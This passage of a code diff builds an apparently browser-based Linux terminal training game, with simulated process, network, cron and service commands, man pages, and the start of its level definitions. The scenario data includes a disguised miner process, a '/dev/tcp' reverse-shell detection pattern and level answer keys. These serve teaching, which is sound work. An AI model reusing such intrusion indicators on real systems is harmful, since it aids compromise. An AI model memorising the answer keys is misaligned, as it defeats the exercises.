+ const bash=g.procs.find(p=>p.me);const me=mkP([g.pidN+1,bash?bash.pid:1,g.user,0,0.1,'pts/0','ps'+(fl?' '+fl:''),{st:hms(clock(g)).slice(0,5)}]);let L=g.procs.concat(me).sort((x,y)=>x.pid-y.pid);
+ if(!all)L=L.filter(p=>p.tty==='pts/0'&&p.u===g.user);
+ if(!all&&!full&&!flat.includes('u')){out(io,'    PID TTY          TIME CMD','hd');L.forEach(p=>io.out.push(`${String(p.pid).padStart(7)} ${p.tty.padEnd(8)}  00:00:00 ${pname(p)}`));return 0}
+ const stat=p=>p.cpu>20?'R':p.pid===1||/^sshd/.test(p.cmd)?'Ss':'S';
+ if(full){out(io,'UID          PID    PPID  C STIME TTY          TIME CMD','hd');L.forEach(p=>io.out.push(`${p.u.padEnd(9).slice(0,9)} ${String(p.pid).padStart(7)} ${String(p.ppid).padStart(7)} ${String(Math.round(p.cpu)).padStart(2)} ${p.st.padEnd(5)} ${p.tty.padEnd(8)} ${p.time.padStart(8)} ${p.cmd}`));return 0}
+ out(io,'USER         PID %CPU %MEM TTY      STAT START   TIME COMMAND','hd');
+ L.forEach(p=>{const s=`${p.u.padEnd(10).slice(0,10)} ${String(p.pid).padStart(5)} ${p.cpu.toFixed(1).padStart(4)} ${p.mem.toFixed(1).padStart(4)} ${p.tty.padEnd(8)} ${stat(p).padEnd(4)} ${p.st.padEnd(5)} ${p.time.padStart(6)} ${p.cmd}`;io.out.push(p.cpu>=40&&!io.pipe?{s,c:'er'}:s)});return 0};
+CMD.top=(g,a,io)=>{const L=g.procs.slice().sort((x,y)=>y.cpu-x.cpu||x.pid-y.pid);const tot=L.reduce((s,p)=>s+p.cpu,0),us=Math.min(99.9,tot/4+0.4),ld=(tot/100+0.08);const fullC=a.includes('-c');
+ io.out.push(`top - ${hms(clock(g))} up 41 days,  ${((n)=>n+(n===1?' user':' users'))(g.who.filter(w=>alive(g,w[4])).length)},  load average: ${ld.toFixed(2)}, ${(ld*.94).toFixed(2)}, ${(ld*.81).toFixed(2)}`,`Tasks: ${L.length+58} total,   ${L.filter(p=>p.cpu>20).length+1} running`,`%Cpu(s): ${us.toFixed(1)} us,  ${(100-us).toFixed(1)} id     (4 cores)`,'');
+ out(io,'    PID USER      %CPU  %MEM COMMAND','hd');L.slice(0,12).forEach(p=>{const s=`${String(p.pid).padStart(7)} ${p.u.padEnd(9).slice(0,9)} ${p.cpu.toFixed(1).padStart(5)} ${p.mem.toFixed(1).padStart(5)} ${fullC?p.cmd:pname(p)}`;io.out.push(p.cpu>=40&&!io.pipe?{s,c:'er'}:s)});
+ if(!io.pipe)out(io,'(one snapshot: real top refreshes until you press q. top -c shows full commands, ps aux shows everything.)','dim');return 0};
+function signal(g,pr,sig,io){if(g.user!=='root'&&pr.u!==g.user){io.err.push(`kill: (${pr.pid}) - Operation not permitted`);return 1}
+ if(pr.pid===1||pr.pid===2)return 0;
+ if(pr.me||g.procs.some(q=>q.me&&q.ppid===pr.pid)){out(io,'That is your own login session. Killing it would just log you out.','dim');return 0}
+ if(pr.trap&&sig!=='KILL'){emit(g,'proc',`${pname(pr)}[${pr.pid}]`,`caught SIG${sig}, ignoring`,'/var/log/syslog');return 0}
+ die(g,pr,sig);return 0}
+function sigOf(x){let m;if((m=x.match(/^-(\d+)$/)))return{1:'HUP',2:'INT',9:'KILL',15:'TERM'}[m[1]]||null;if((m=x.match(/^-(?:SIG)?([A-Za-z]+)$/)))return SIGN[m[1].toUpperCase()]?m[1].toUpperCase():null;return undefined}
+CMD.kill=(g,a,io)=>{let sig='TERM';const ids=[];for(let i=0;i<a.length;i++){const x=a[i];if(x==='-l'){out(io,' 1) SIGHUP   2) SIGINT   9) SIGKILL  15) SIGTERM');return 0}
+  if(x==='-s'){const v=(a[++i]||'').toUpperCase().replace(/^SIG/,'');if(!SIGN[v]){io.err.push(`kill: ${v}: invalid signal specification`);return 1}sig=v;continue}
+  const s=sigOf(x);if(s===null){io.err.push(`kill: ${x.slice(1)}: invalid signal specification`);return 1}if(s)sig=s;else ids.push(x)}
+ if(!ids.length){io.err.push('kill: usage: kill [-s sigspec | -signum] pid ...');return 2}let rc=0;
+ for(const x of ids){if(!/^\d+$/.test(x)){io.err.push(`bash: kill: ${x}: arguments must be process or job IDs`);rc=1;continue}const pr=g.procs.find(p=>p.pid===+x);if(!pr){io.err.push(`bash: kill: (${x}) - No such process`);rc=1;continue}rc|=signal(g,pr,sig,io)}
+ return rc};
+CMD.pkill=(g,a,io,nm)=>{let sig='TERM';const names=[];for(const x of a){const s=sigOf(x);if(s)sig=s;else names.push(x)}if(!names.length){io.err.push(`${nm}: no process name specified`);return 2}
+ let n=0;for(const x of names){const re=nm==='pkill'?new RegExp(x.replace(/[.*+?^${}()|[\]\\]/g,'\\$&')):null;for(const p of g.procs.slice())if(!p.me&&(re?re.test(pname(p)):pname(p)===x)&&(g.user==='root'||p.u===g.user)){signal(g,p,sig,io);n++}}
+ if(!n){if(nm==='killall')io.err.push(`${names[0]}: no process found`);return 1}return 0};
+CMD.netstat=(g,a,io,nm)=>{const fl=a.join('').replace(/-/g,'');const Lf=fl.includes('l'),Af=fl.includes('a'),Pf=fl.includes('p'),Nf=fl.includes('n'),Tf=fl.includes('t'),Uf=fl.includes('u');
+ const SV={22:'ssh',80:'http',443:'https',5432:'postgresql',6379:'redis',53:'domain'};const nmA=s=>Nf?s:s.replace(/:(\d+)$/,(m,p)=>':'+(SV[p]||p));
+ const rows=g.net.filter(c=>alive(g,c.pid)&&(Af||(Lf?c.st==='LISTEN':c.st!=='LISTEN'))&&(!(Tf||Uf)||(Tf&&c.p==='tcp')||(Uf&&c.p==='udp')));
+ const own=c=>{const p=g.procs.find(q=>q.pid===c.pid);return g.user==='root'||(p&&p.u===g.user)};
+ if(nm==='ss'){out(io,`Netid State      Local Address:Port      Peer Address:Port   ${Pf?'Process':''}`,'hd');
+  rows.forEach(c=>io.out.push(`${c.p.padEnd(5)} ${(c.st==='LISTEN'?'LISTEN':'ESTAB').padEnd(10)} ${nmA(c.l).padEnd(23)} ${nmA(c.r).padEnd(19)} ${Pf&&own(c)?`users:(("${c.prog.split(' ')[0].replace(':','')}",pid=${c.pid}))`:''}`));return 0}
+ out(io,Lf&&!Af?'Active Internet connections (only servers)':Af?'Active Internet connections (servers and established)':'Active Internet connections (w/o servers)');
+ out(io,`Proto Local Address          Foreign Address        State       ${Pf?'PID/Program name':''}`,'hd');
+ rows.forEach(c=>io.out.push(`${c.p.padEnd(5)} ${nmA(c.l).padEnd(22)} ${nmA(c.r).padEnd(22)} ${c.st.padEnd(11)} ${Pf?(own(c)?c.pid+'/'+c.prog:'-'):''}`));
+ if(Pf&&g.user!=='root')out(io,'(Not all processes could be identified, non-owned process info will not be shown, you would have to be root to see it all.)','dim');return 0};
+CMD.who=(g,a,io,nm)=>{const W=g.who.filter(w=>alive(g,w[4]));
+ if(nm==='w'){const tot=g.procs.reduce((s,p)=>s+p.cpu,0)/100;out(io,` ${hms(clock(g))} up 41 days,  ${W.length} users,  load average: ${tot.toFixed(2)}, ${(tot*.9).toFixed(2)}, ${(tot*.8).toFixed(2)}`);out(io,'USER     TTY      FROM             LOGIN@   WHAT','hd');
+  W.forEach(w=>{const kids=g.procs.filter(p=>p.tty===w[1]||p.ppid===w[4]);const k=kids[kids.length-1];io.out.push(`${w[0].padEnd(8)} ${w[1].padEnd(8)} ${w[2].padEnd(16)} ${w[3].padEnd(8)} ${w[5]||(w[0]===g.L.user&&w[1]==='pts/0'?'w':k?k.cmd:'-bash')}`)});return 0}
+ W.forEach(w=>io.out.push(`${w[0].padEnd(9)}${w[1].padEnd(13)}2026-12-13 ${w[3]} (${w[2]})`));return 0};
+CMD.last=(g,a,io)=>{const L=g.L;io.out.push(`${L.user.padEnd(8)} pts/0        ${g.from.padEnd(16)} Sun Dec 13 ${L.clock.slice(0,5)}   still logged in`);(L.last||[]).forEach(l=>io.out.push(l));io.out.push('','wtmp begins Tue Dec  1 00:00:02 2026');return 0};
+CMD.crontab=(g,a,io)=>{const{f}=opt(a,'u');const u=typeof f.u==='string'&&f.u?f.u:g.user;
+ if(f.u&&g.user!=='root'&&u!==g.user){io.err.push('crontab: must be privileged to use -u');return 1}if(!g.users[u]){io.err.push(`crontab: user '${u}' unknown`);return 1}
+ const p='/var/spool/cron/crontabs/'+u,n=g.fs[p];
+ if(f.e){io.err.push('crontab -e opens an editor, and this box has none. Read with crontab -l, remove with crontab -r, or edit the file with sed.');return 1}
+ if(f.r){if(!n){io.err.push(`no crontab for ${u}`);return 1}delete g.fs[p];const H=g.L.on&&g.L.on.rm;if(H)H(g,p,n);return 0}
+ if(f.l){if(!n){io.err.push(`no crontab for ${u}`);return 1}io.out.push(...n.c.split('\n'));return 0}
+ io.err.push('usage: crontab [-u user] -l | -r');return 1};
+CMD.systemctl=(g,a,io)=>{const{args}=opt(a);const verb=args[0]||'list-units',nm=(args[1]||'').replace(/\.service$/,'');
+ if(verb==='list-units'||verb==='list-unit-files'){out(io,'UNIT                      LOAD   ACTIVE   SUB     DESCRIPTION','hd');Object.keys(g.svcs).sort().forEach(k=>{const s=g.svcs[k],on=s.active&&alive(g,s.pid);io.out.push(`${(k+'.service').padEnd(25)} loaded ${(on?'active':s.active?'activating':'inactive').padEnd(8)} ${(on?'running':'dead').padEnd(7)} ${s.d}`)});return 0}
+ if(verb==='daemon-reload')return 0;
+ if(!nm){io.err.push('Too few arguments.');return 1}const s=g.svcs[nm];
+ if(!s){io.err.push(verb==='status'?`Unit ${nm}.service could not be found.`:`Failed to ${verb} ${nm}.service: Unit ${nm}.service not found.`);return 5}
+ const p=g.procs.find(q=>q.pid===s.pid&&s.active);
+ if(verb==='status'){out(io,`● ${nm}.service - ${s.d}`,p?'ok':'');io.out.push(`     Loaded: loaded (${s.unit}; ${s.en?'enabled':'disabled'}; preset: enabled)`,`     Active: ${p?`active (running) since Sun 2026-12-13 ${s.since||'00:00:04'} UTC`:s.active?'activating (auto-restart)':'inactive (dead)'}`);
+  if(p)io.out.push(`   Main PID: ${p.pid} (${pname(p)})`,`     CGroup: /system.slice/${nm}.service`,`             └─${p.pid} ${p.cmd}`);return p?0:3}
+ if(verb==='is-active'){out(io,p?'active':'inactive');return p?0:3}if(verb==='is-enabled'){out(io,s.en?'enabled':'disabled');return s.en?0:1}
+ if(!['stop','start','restart','enable','disable'].includes(verb)){io.err.push(`Unknown command verb '${verb}'.`);return 1}
+ if(g.user!=='root'){io.err.push(`Failed to ${verb} ${nm}.service: Interactive authentication required.`,`See system logs and 'systemctl status ${nm}.service' for details.`);return 1}
+ if(verb==='stop'||verb==='restart'){s.active=false;if(p)die(g,p,'TERM');if(verb==='stop')emit(g,'svc','systemd[1]',`Stopped ${nm}.service - ${s.d}.`,'/var/log/syslog')}
+ if(verb==='start'||verb==='restart'){if(!(s.active&&alive(g,s.pid)))startSvc(g,nm)}
+ if(verb==='disable'){if(s.en)out(io,`Removed "/etc/systemd/system/multi-user.target.wants/${nm}.service".`);s.en=0}
+ if(verb==='enable'){if(!s.en)out(io,`Created symlink /etc/systemd/system/multi-user.target.wants/${nm}.service → ${s.unit}.`);s.en=1}
+ return 0};
+const disk=g=>{const D=g.L.disk||[40*GiB,9.1*GiB];let u=D[1]+(g.fl.held||0);for(const k in g.fs){const n=g.fs[k];if(n.t==='f')u+=size(n)}return{size:D[0],used:u}};
+CMD.df=(g,a,io)=>{const{f}=opt(a);const D=disk(g),H=f.h?hum:(b=>String(Math.round(b/1024)));const pct=Math.ceil(D.used/D.size*100);
+ out(io,`Filesystem     ${(f.h?'Size':'1K-blocks').padStart(9)} ${'Used'.padStart(9)} ${'Avail'.padStart(9)} Use% Mounted on`,'hd');
+ const row=(fs,s,u,m)=>io.out.push(`${fs.padEnd(14)} ${H(s).padStart(9)} ${H(u).padStart(9)} ${H(Math.max(0,s-u)).padStart(9)} ${(Math.min(100,Math.ceil(u/s*100))+'%').padStart(4)} ${m}`);
+ const r0=`/dev/sda1      ${H(D.size).padStart(9)} ${H(D.used).padStart(9)} ${H(Math.max(0,D.size-D.used)).padStart(9)} ${(Math.min(100,pct)+'%').padStart(4)} /`;io.out.push(pct>=90&&!io.pipe?{s:r0,c:'er'}:r0);
+ row('tmpfs',3.9*GiB,1.2*1048576,'/run');row('tmpfs',3.9*GiB,0,'/dev/shm');return 0};
+CMD.du=(g,a,io)=>{const{f,args}=opt(a,'d');if(!args.length)args.push('.');const md=f.d!=null&&f.d!==true?+f.d:f['max-depth']!=null?+f['max-depth']:f.s?0:1e9;const H=f.h?hum:(b=>String(Math.ceil(b/1024)));
+ for(const x of args){const p=abs(g,x),st=look(g,p);if(st.e){io.err.push(`du: cannot access '${x}': ${st.e}`);continue}const lines=[];
+  const tot=(q,dep,d)=>{const n=g.fs[q];if(n.t!=='d'){if(dep===0||f.a)lines.push([size(n),d]);return size(n)}let s=4096;
+   if(!perm(g,n,4)||!perm(g,n,1)){io.err.push(`du: cannot read directory '${d}': Permission denied`);if(dep<=md)lines.push([s,d]);return s}
+   for(const k of kids(g,q))s+=tot(k,dep+1,d.endsWith('/')?d+bn(k):d+'/'+bn(k));if(dep<=md)lines.push([s,d]);return s};
+  tot(p,0,x);lines.forEach(([s,d])=>io.out.push(H(s).padEnd(7)+' '+d))}return 0};
+CMD.truncate=(g,a,io)=>{const{f,args}=opt(a,'s');if(f.s==null||f.s===true||!args.length){io.err.push("truncate: you must specify '-s SIZE' and a file, e.g. truncate -s 0 big.log");return 1}
+ const sz=parseInt(f.s,10)||0;for(const x of args){const p=abs(g,x),st=look(g,p);if(st.e){io.err.push(`truncate: cannot open '${x}' for writing: ${st.e}`);continue}if(!perm(g,st.n,2)){io.err.push(`truncate: cannot open '${x}' for writing: Permission denied`);continue}setC(g,p,st.n,'');if(sz)st.n.sz=sz}return 0};
+CMD['ssh-keygen']=(g,a,io)=>{const{f}=opt(a,'f');if(!f.l||!f.f){io.err.push('ssh-keygen: on this box use  ssh-keygen -lf FILE  to list key fingerprints');return 1}const n=readable(g,f.f,'ssh-keygen',io);if(!n)return 1;
+ for(const l of n.c.split('\n')){const m=l.trim().match(/^(ssh-(ed25519|rsa))\s+(\S+)\s*(.*)$/);if(m)io.out.push(`${m[2]==='rsa'?3072:256} SHA256:${fp(m[3])} ${m[4]||'no comment'} (${m[2]==='rsa'?'RSA':'ED25519'})`)}return 0};
+CMD.history=(g,a,io)=>{if(a[0]==='-c'){g.hist=[];return 0}g.hist.forEach((h,i)=>io.out.push(String(i+1).padStart(5)+'  '+h));return 0};
+CMD.clear=(g,a,io)=>{io.act='clear';return 0};
+CMD.exit=(g,a,io)=>{if(g.su.length){const [u,c]=g.su.pop();g.user=u;g.cwd=c;out(io,'logout');return 0}io.act='exit';return 0};CMD.logout=CMD.exit;
+CMD.hint=(g,a,io)=>{const i=g.gok.findIndex(x=>!x);if(i<0||g.done){out(io,'Nothing left to do here.','dim');return 0}const G=g.L.goals[i],k=g.hstep[i]||0;g.hstep[i]=Math.min(k+1,G.h.length-1);g.hints++;
+ out(io,`hint ${k+1}/${G.h.length} for: ${G.t}`,'hi');out(io,'  '+G.h[k],'hi');if(g.hints===1)out(io,'(That costs the no-hints star for this run. Idle nudges in the feed stay free.)','dim');beat(g,'hint',G.h[k]);return 0};
+CMD.submit=(g,a,io)=>{const v=a.join(' ').trim().replace(/^["']|["']$/g,'');if(!v){out(io,'usage: submit ANSWER    for example: submit 203.0.113.7','dim');return 1}const L=g.L;
+ if(!L.goals.some((G,i)=>G.a&&!g.sub[i])){out(io,'There is nothing to submit on this machine: the goals are about fixing it.','dim');return 1}
+ let hit=false;L.goals.forEach((G,i)=>{if(!G.a||g.sub[i]||hit)return;if(G.a.some(x=>x.toLowerCase()===v.toLowerCase())){g.sub[i]=true;hit=true}});
+ if(hit){out(io,`✓ Correct: ${v}`,'ok');return 0}const w=L.goals.map(G=>G.wrong&&G.wrong[v.toLowerCase()]).find(Boolean);out(io,w||`✗ "${v}" is not it. Keep digging.`,'er');return 1};
+CMD.help=(g,a,io)=>{[['Files','ls cd pwd cat less head tail find rm'],['Text','grep wc sort uniq cut awk sed echo'],['Access','whoami id chmod chown sudo'],['Processes','ps top kill pkill systemctl'],['Network','netstat ss who w last'],['System','crontab df du truncate date hostname uname ssh-keygen'],['Game','hint submit history clear man exit']].forEach(([k,v])=>io.out.push(seg([[k.padEnd(11),'hd'],[v,'']])));
+ io.out.push('',"Pipes:     ps aux | grep miner | head -3","Redirect:  echo hello > note.txt    find / -name x 2>/dev/null",'Keys:      Tab completes, Up/Down recalls, Ctrl+L clears, Esc pauses','man CMD explains a command. hint gives a direct tip but costs a star.');return 0};
+const MAN={
+ls:'ls [-l] [-a] [-h] [-t] [-r] [PATH...]\nList directory contents.\n  -l  long format: permissions, links, owner, group, size, date, name\n  -a  include hidden entries (names that start with a dot)\n  -h  human sizes (4.0K, 26G) with -l    -t  newest first    -r  reverse\nReading -rwxr-x---: the first char is the type (d = directory), then three\nrwx triplets for the owner, the group and everyone else ("others").',
+cd:'cd [DIR]\nChange the working directory. cd alone goes home (~), cd .. goes up one level,\ncd - goes back to the previous directory. You need x (execute) permission on a\ndirectory to enter it.',
+pwd:'pwd\nPrint the full path of the working directory.',
+cat:'cat [-n] FILE...\nPrint files. -n numbers the lines. With no file it copies its input, so it\nworks in pipes. less and more page through a file; here they act like cat.',
+head:'head [-n N] [FILE...]\nPrint the first 10 lines (or N). head -5 also works. Reads a pipe if no file.',
+tail:'tail [-n N] [FILE...]\nPrint the last 10 lines (or N). tail -n +20 starts at line 20.\ntail -f follows a growing file; the Live feed panel plays that role here.',
+grep:'grep [-i] [-v] [-n] [-c] [-r] [-l] [-w] [-E] [-A N] PATTERN [FILE...]\nPrint lines that match a pattern (a regular expression).\n  -i ignore case    -v invert: lines that do NOT match    -n line numbers\n  -c count matches  -r search a whole directory tree      -l file names only\n  -w whole words    -E extended regex (a|b, x+)           -A/-B/-C N context\nQuote patterns that contain spaces: grep " 500 " access.log',
+find:'find [PATH...] [TESTS]\nWalk a directory tree and print every path that passes all tests.\n  -name GLOB   e.g. -name "*.log" (quote it!)   -iname ignores case\n  -type f|d    files or directories             -user NAME   owned by NAME\n  -perm -002   has all these bits (here: writable by others); -perm /o+w any\n  -size +100M  bigger than 100 MiB (k, M, G)    -maxdepth N\nAdd 2>/dev/null to hide "Permission denied" noise.',
+ps:'ps [aux | -ef]\nList processes. Plain ps shows only your terminal. ps aux shows every process\nwith its user, PID, %CPU, %MEM and full command line; ps -ef adds the parent\nPID (PPID). Names can lie: check the path and the CPU, not just the name.',
+top:'top [-c]\nShow processes sorted by CPU use. Real top refreshes live (q quits); here you\nget one snapshot. -c shows full command lines.',
+kill:'kill [-SIGNAL] PID...\nSend a signal to a process. The default is SIGTERM (15), a polite request\nthat a program may catch or ignore. kill -9 (SIGKILL) cannot be caught: the\nkernel ends the process. You can only signal your own processes unless root.\npkill NAME and killall NAME pick processes by name instead of PID.',
+pkill:'pkill [-SIGNAL] PATTERN    killall [-SIGNAL] NAME\nSignal every process whose name matches. Careful: it can hit more than you meant.',
+chmod:'chmod MODE FILE...   (-R for a whole tree)\nChange permissions. Only the owner or root may do it.\nOctal: each digit is r=4 + w=2 + x=1 for owner, group, others.\n  644 rw-r--r--   640 rw-r-----   600 rw-------   755 rwxr-xr-x\nSymbolic: o-w (others lose write), g+r, u=rwx, go-rwx, a+x.',
+chown:'chown USER[:GROUP] FILE...   (-R for a whole tree)\nChange the owner and group of files. Only root may give files away, so\nordinary users need sudo for it.',
+sudo:'sudo COMMAND\nRun one command as root, if your account is allowed (it is in the sudo group).\nsudo -l lists what you may run. sudo -i opens a root shell; exit leaves it.',
+whoami:'whoami\nPrint your user name.',id:'id [USER]\nPrint user and group IDs. Group membership decides the middle rwx triplet.',
+history:'history\nList the commands you typed. !! repeats the last one, !N repeats number N.',
+echo:'echo [-n] [-e] TEXT\nPrint text. Combine with > to write a file (replacing it) or >> to append:\n  echo "PermitRootLogin no" >> sshd_config\n  > big.log   on its own empties a file.',
+man:'man COMMAND\nShow the manual page for a command.',help:'help\nList every command this box understands.',clear:'clear\nClear the screen (Ctrl+L does the same).',
+hint:'hint\nShow a direct tip for the current goal. Costs the no-hints star for this run.',
+submit:'submit ANSWER\nHand in an answer the level asks for, like an IP address, a code or a name.',
+rm:'rm [-r] [-f] FILE...\nRemove files (-r for directories). There is no undo and no trash can. You need\nwrite permission on the directory that holds the file, not on the file itself.',
+crontab:'crontab [-u USER] -l | -r\ncron runs jobs on a schedule. Each user can have a crontab: -l lists it, -r\nremoves it, -u USER picks another user (root only). System jobs live in\n/etc/crontab and /etc/cron.d/*. Line format:\n  m h dom mon dow [user] command      */5 = every 5, * = every.',
+netstat:'netstat -tulpn | -tnp     ss -tulpn | -tnp\nList network sockets. -t TCP, -u UDP, -l listening only, -a all, -n numeric\nports, -p show the PID/program (root sees all). ESTABLISHED lines are live\nconnections to another machine.',
+ss:'ss -tulpn | -tnp\nThe modern replacement for netstat, same flags.',
+who:'who    w\nShow who is logged in, on which terminal, and from where. w adds what they run.',
+last:'last\nShow recent logins from /var/log/wtmp, newest first.',
+wc:'wc [-l] [-w] [-c] [FILE...]\nCount lines, words and bytes. grep x file | wc -l counts matching lines.',
+sort:'sort [-n] [-r] [-u] [-k N] [-t SEP]\nSort lines. -n numeric, -r reverse, -k N by field N.',
+uniq:'uniq [-c] [-d]\nCollapse repeated neighbour lines (sort first!). -c counts them.\n  grep Failed auth.log | awk \'{print $11}\' | sort | uniq -c | sort -nr',
+cut:'cut -d SEP -f LIST\nPrint selected fields: cut -d: -f1 /etc/passwd lists user names.',
+awk:'awk [-F SEP] \'[/regex/] {print $N, ...}\'\nA tiny text language. $1 is the first field, $NF the last, $0 the whole line.',
+sed:"sed [-i] [-n] SCRIPT [FILE]\nStream editor. -i edits the file in place.\n  sed -i '/old-laptop/d' file   delete matching lines\n  sed 's/debug/info/' file       replace text (add g for every match)\n  sed -n '/x/p' file             print only matching lines",
+systemctl:'systemctl status|start|stop|restart|enable|disable NAME\nControl systemd services. stop ends it now; disable stops it starting at boot.\nA service with Restart=always comes straight back if you only kill its process.\nsystemctl list-units lists every service.',
+df:'df [-h]\nShow free space per filesystem. -h human sizes.',
+du:'du [-s] [-h] [-d N] [PATH...]\nShow how much space files and directories use. du -sh /var/log/* is a classic.',
+truncate:'truncate -s SIZE FILE\nSet a file to an exact size. truncate -s 0 empties a log in place, which frees\nthe space even while a program still has the file open (rm would not).',
+'ssh-keygen':'ssh-keygen -lf FILE\nPrint the fingerprint of every public key in FILE (like authorized_keys).\nsshd logs the same SHA256 fingerprint when someone logs in with a key.',
+date:'date\nPrint the time on this box.',hostname:'hostname\nPrint the machine name.',uname:'uname [-a]\nPrint system information.',exit:'exit\nLeave a sudo -i root shell, or log out of the machine (back to the level list).'};
+MAN.less=MAN.more=MAN.cat;MAN.w=MAN.who;MAN.killall=MAN.pkill;
+CMD.man=(g,a,io)=>{const k=a[a.length-1];if(!k){io.err.push('What manual page do you want?');return 1}const m=MAN[k];if(!m){io.err.push(`No manual entry for ${k}`);return 16}
+ m.split('\n').forEach((l,i)=>io.out.push(i?l:{s:l,c:'hd'}));return 0};
+const NAMES=Object.keys(CMD).concat(Object.keys(ALIAS),['sudo']).sort();
+function complete(g,line){const m=line.match(/^(.*?)(\S*)$/),pre=m[1],w=m[2];const first=!pre.trim()||/(\||;|&&|sudo)\s*$/.test(pre);
+ let opts=[];if(first&&!w.includes('/'))opts=NAMES.filter(c=>c.startsWith(w)).map(c=>[c,false]);
+ else{let wd=w,disp='';if(w.startsWith('~')){wd=home(g)+w.slice(1);disp='~'}const cut=wd.lastIndexOf('/'),dir=cut<0?'':wd.slice(0,cut+1),part=wd.slice(cut+1);const da=abs(g,dir||'.'),n=g.fs[da];
+  if(n&&n.t==='d'&&perm(g,n,4))opts=kids(g,da).map(k=>bn(k)).filter(b=>b.startsWith(part)&&(b[0]!=='.'||part[0]==='.')).map(b=>[(disp?'~'+(dir.slice(home(g).length)):dir)+b,g.fs[(da==='/'?'':da)+'/'+b].t==='d'])}
+ if(!opts.length)return{line,opts:[]};
+ if(opts.length===1){const [o,d]=opts[0];return{line:pre+o+(d?'/':' '),opts:[]}}
+ let c=opts[0][0];for(const [o] of opts)while(!o.startsWith(c))c=c.slice(0,-1);return{line:pre+c,opts:opts.map(o=>bn(o[0])+(o[1]?'/':''))}}
+const prompt=g=>{const h=home(g);const d=g.cwd===h?'~':g.cwd.startsWith(h+'/')?'~'+g.cwd.slice(h.length):g.cwd;return `${g.user}@${g.L.host}:${d}${g.user==='root'?'#':'$'} `};
+
+/* ---------- levels ---------- */
+const sl=(h,t,src,msg,day)=>`${day||DAY} ${hms(t)} ${h} ${src}: ${msg}`;
+const TEAMS=['nullbyte','segfault','bitflip','sudo_sandwich','0xcafe','packet_pals'];
+const canW=(g,u,p)=>{const st=look(g,p,u);if(st.n)return perm(g,st.n,2,u);const d=g.fs[par(p)];return !!d&&!look(g,par(p),u).e&&perm(g,d,2,u)&&perm(g,d,1,u)};
+const load=g=>(g.procs.reduce((s,p)=>s+p.cpu,0)/100+.1).toFixed(2);
+const DB5='/srv/app/config/db.conf',DEP5='/srv/app/bin/deploy.sh',OUT6='/srv/payroll/out',CSV6='/srv/payroll/out/2026-12.csv',CT7='/var/spool/cron/crontabs/www-data',AK9='/home/deploy/.ssh/authorized_keys',DBG='/var/log/app/debug.log',AK12='/root/.ssh/authorized_keys';
+const KEY9=n=>'ssh-ed25519 '+kb(n);
+const MINER7={ppid:1,u:'www-data',cpu:88.4,mem:0.9,tty:'?',cmd:'/var/tmp/.u/sysguard -B',nohup:1};
+const APPRE=/opt\/app\/bin\/app/;
+const wwCount=g=>Object.keys(g.fs).filter(k=>k.startsWith('/srv/app/')&&g.fs[k].t==='f'&&g.fs[k].m&2).length;
+const intr8=g=>g.procs.some(p=>p.u==='backup'||/dev\/tcp/.test(p.cmd));
+const LEVELS=[
+{id:'first',n:'First login',host:'lab01',user:'intern',cwd:'/home/intern',clock:'08:52:00',tag:'ls · cd · cat · pwd',
+ story:'Day one on the ops team. Your mentor Dana left a note in your home folder with today\'s door code. Find it and submit the code.',
+ lesson:'ls, cd and cat are how you look around any Linux machine, and pwd tells you where you are. Every other skill builds on these.',
+ users:{intern:[1001],dana:[1002,'dana,sudo,adm'],sam:[1003],priya:[1004]},
+ fs:()=>({'/home/intern/README.txt':J(['Welcome to the ops lab!','','The basics:','  ls          list the files in this folder','  cd notes    move into the notes folder','  cd ..       go back up one folder','  cat FILE    print a file','  pwd         show where you are','','Dana left today\'s door code in one of your notes.','When you have it, type:  submit CODE']),
+  '/home/intern/notes/todo.txt':J(['- collect laptop  [done]','- read the note from Dana','- learn grep (tomorrow)']),
+  '/home/intern/notes/welcome.txt':J(['Hi! I\'m Dana, your mentor this week.','The lab door code changes every day. Today it is:','','    TEAL-4419','','Submit it so I know you made it in.',' -- dana']),
+  '/home/intern/notes/lunch.txt':'Tacos on Thursday. Bring cash.','/home/dana/plans.txt':['secret plans','dana',0o600],'/var/log/mail.log':['','syslog:adm',0o640]}),
+ goals:[{t:'Find Dana\'s note and submit the door code',a:['TEAL-4419'],h:['Type ls to see what is in your home folder, then cat README.txt to read it.','The note is in the notes folder: cd notes, then ls, then cat welcome.txt','Type: submit TEAL-4419'],n:'Not sure where to start? Type ls and press Enter.'}],
+ par:[150,8],clues:[[/TEAL-4419/,'that looks like the door code. Hand it in with submit.']],
+ script:[[0.5,'chat','dana','morning! your account is live. have a look around.'],[26,'door','badge-door[311]','lab-3F: code accepted for dana','/var/log/syslog'],[70,'chat','dana','standup in 10 minutes, bring the door code!'],[150,'chat','dana','grabbing coffee, back in 5']],
+ amb:[(g,r)=>['door','badge-door[311]',`lab-3F: wrong code from ${pk(r,['sam','priya','lee'])} (still using yesterday's code)`,'/var/log/syslog'],
+  (g,r)=>['auth',`sshd[${ri(r,2000,2900)}]`,`Accepted publickey for ${pk(r,['dana','sam','priya'])} from 10.0.4.${ri(r,10,60)} port ${ri(r,40000,60000)} ssh2`,'/var/log/auth.log'],
+  (g,r)=>['mail',`postfix/local[${ri(r,3000,3900)}]`,`delivered to intern: "${pk(r,['Welcome to Ops','Standup notes','Your laptop is ready','On-call rota (draft)','Lunch on Thursday?'])}"`,'/var/log/mail.log'],
+  (g,r)=>['login','systemd-logind[402]',`New session ${ri(r,5,40)} of user ${pk(r,['dana','sam','priya'])}.`,'/var/log/syslog']],
+ sol:['ls','cat README.txt','cd notes','ls','cat welcome.txt','submit TEAL-4419']},
+
+{id:'hidden',n:'Hidden in plain sight',host:'ctf-warmup',user:'player',cwd:'/home/player',clock:'14:00:00',tag:'ls -a · find -name',
+ story:'A capture-the-flag warm-up. The flag looks like FLAG{...} and is somewhere under ~/challenge. Names that start with a dot are hidden from a plain ls.',
+ lesson:'Dot files hide from ls, not from ls -a or find. Config files and attackers both love them.',
+ users:{player:[1001]},
+ fs:()=>{const c='/home/player/challenge/';return{[c+'README']:J(['ROUND 2: HIDDEN','','The flag is in this folder tree, somewhere you cannot see at first.','It looks like FLAG{something}.','','Organiser tip: ls has an option that shows ALL files.','Second tip: find searches a whole tree by name, e.g.','  find ~/challenge -name "*.txt"']),
+  [c+'notes.txt']:'Nothing here. Keep looking.',[c+'logs/round1.log']:J(['14:00 round 1 opened','14:31 round 1 closed, 14 teams solved it']),[c+'logs/flag.txt']:'FLAG{decoy_not_this_one}',
